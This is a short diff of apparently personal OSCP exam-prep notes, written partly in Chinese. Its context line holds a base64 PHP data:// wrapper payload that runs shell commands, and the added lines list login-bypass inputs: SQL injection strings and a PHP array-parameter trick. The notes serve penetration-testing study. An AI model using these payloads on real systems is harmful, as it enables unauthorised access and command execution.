@@ -166,10 +166,12 @@ data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 1，尝试default credential
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2599371086
 
-2. 尝试bypass方法
+2. 尝试bypass方法 or SQL injection
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2600825055
 ```
 e.g.
+'password[]='
+'OR '' = '
 'OR 1=1 #
 ```
 
